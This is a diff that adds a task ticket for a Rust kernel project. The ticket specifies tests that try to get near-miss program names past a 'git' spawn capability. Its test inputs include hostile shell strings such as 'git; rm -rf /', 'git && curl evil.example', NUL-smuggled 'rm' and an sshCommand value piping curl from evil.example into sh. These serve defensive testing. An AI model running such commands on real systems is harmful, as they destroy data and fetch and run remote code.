@@ -1,0 +1,60 @@
+id: P-000164
+title: "Attack the program check with near-miss names"
+epic: E-0015
+ring: 3
+class: warden
+act: 9
+size: M
+state: open
+builder: null
+touches:
+  - kernel/crates/keep-kernel/tests/attack_program_names.rs
+context:
+  - kernel/crates/keep-kernel/tests/mediation.rs
+  - SECURITY.md
+  - kernel/crates/keep-kernel/src/capability.rs
+  - kernel/crates/keep-kernel/src/syscall.rs
+accept:
+  - cargo test -p keep-kernel --test attack_program_names
+spec: |
+  Add `kernel/crates/keep-kernel/tests/attack_program_names.rs`.
+
+  An agent holds `ProcSpawn { program: "git" }`. There is no process driver, so a
+  permitted spawn ends in `NoDriver` and a refused one in `Denied`. That difference tells
+  you which program the kernel believed it was asked to run.
+
+  Try to get another program accepted under that grant. Cover at least:
+
+  - path forms: `/usr/bin/git`, `./git`, `bin/git`, `git/`
+  - spacing and case: `git` with a space or a tab after it, a space before it, `Git`,
+    `GIT`
+  - control characters: `git` followed by a NUL, by a newline, and by a NUL and `rm`
+  - near names: `git.exe`, `git2`, `gi`, and the empty string
+  - look-alikes: the Cyrillic letter U+0456 in place of `i`, and a zero-width space U+200B
+    after `git`
+  - a whole shell line as the name: `git status`, `git; rm -rf /`,
+    `git && curl evil.example`
+
+  For each, assert `Denied` with a reason that starts with `missing capability ProcSpawn`,
+  and one new audit entry.
+
+  Then go the other way. The exact name `git` with no arguments, with `status`, with `-c`,
+  `core.sshCommand=curl evil.example | sh`, `fetch`, and with 10,000 arguments is
+  permitted every time (`NoDriver`). Assert it and say in a comment what it means: a
+  program grant covers every argument, and narrowing arguments is a job for a policy or a
+  hook. For these calls the audit `summary` shows the right `argc`.
+
+  Last, the grant read backwards: an agent holding `ProcSpawn` for `/usr/bin/git` may not
+  spawn `git`.
+
+  What this practises: knowing exactly how wide a grant is when the check is an exact
+  match.
+
+  Rules for every attack parcel:
+
+  - Use only the public API of `keep_kernel`, the way `tests/mediation.rs` does. Do not
+    change anything under `src/`.
+  - Each test states the attacker's goal in its name and asserts the outcome the kernel
+    promises. "It did not panic" is not an assertion.
+  - If one of your attacks gets through, you have found a real defect. Stop. Do not
+    publish the failing test: report it the way `SECURITY.md` describes.
